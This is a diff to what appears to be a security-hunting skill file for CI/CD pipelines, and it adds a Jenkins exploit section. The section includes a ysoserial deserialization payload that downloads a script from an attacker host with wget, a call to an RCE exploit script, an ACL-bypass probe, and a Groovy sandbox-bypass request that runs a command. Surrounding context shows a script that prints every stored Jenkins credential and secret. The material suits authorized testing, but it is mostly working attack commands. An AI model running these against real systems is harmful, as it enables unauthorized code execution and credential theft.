@@ -1,7 +1,7 @@
 ---
 name: hunt-cicd
 description: Hunt CI/CD pipeline vulnerabilities — GitHub Actions workflow injection (pull_request_target + untrusted input), Jenkins script console RCE, GitLab CI runner token exposure, Terraform state file leakage, artifact leakage, GitHub Actions secrets in logs, pipeline environment variable disclosure. Use when target has public GitHub org, exposed CI dashboards, or build artifacts are reachable.
-sources: hackerone_public, github_security_research, cve_database
+sources: github, hackerone_public, github_security_research, cve_database
 ---
 
 # HUNT-CICD — CI/CD Pipeline Security
@@ -49,6 +49,39 @@ import com.cloudbees.plugins.credentials.common.*
 def creds = CredentialsProvider.lookupCredentials(StandardCredentials.class)
 creds.each { println it.id + " : " + (it.hasProperty("secret") ? it.secret : "") }
 '
+
+## Phase 1b — Jenkins Specific CVEs & Exploits
+
+### CVE-2015-8103 — Deserialization RCE (Jenkins ≤ 1.638)
+```bash
+# Generate ysoserial payload
+java -jar ysoserial-master.jar CommonsCollections1 'wget myip:myport -O /tmp/a.sh' > payload.out
+
+# Exploit via RCE script
+./jenkins_rce.py jenkins_ip jenkins_port payload.out
+```
+
+### CVE-2018-1000861 — Auth/ACL Bypass (Jenkins < 2.150.1)
+```bash
+# Test if /securityRealm/user/admin/search returns valid data
+curl -k -4 -s https://$TARGET/securityRealm/user/admin/search/index?q=a
+# If returns valid data → vulnerable
+```
+
+### CVE-2019-1003030 — CheckScript RCE (Jenkins ≤ 2.63)
+```bash
+# Sandbox bypass via Groovy checkScript
+GET /jenkins/securityRealm/user/admin/descriptorByName/org.jenkinsci.plugins.scriptsecurity.sandbox.groovy.SecureGroovyScript/checkScript?sandbox=true&value=public%20class%20x%20%7B%20public%20x%28%29%7B%22ping%20-c%201%20xx.xx.xx.xx%22.execute()%7D%7D
+```
+
+### Default Credentials & Unauthenticated Dashboard
+```bash
+# Try admin/admin
+curl -s "https://$TARGET/login" | grep -i "jenkins"
+
+# Check for unauthenticated dashboard
+curl -s "https://$TARGET/" | grep -i "jenkins"
+# If no login form shown → dashboard is public
 ```
 
 ---
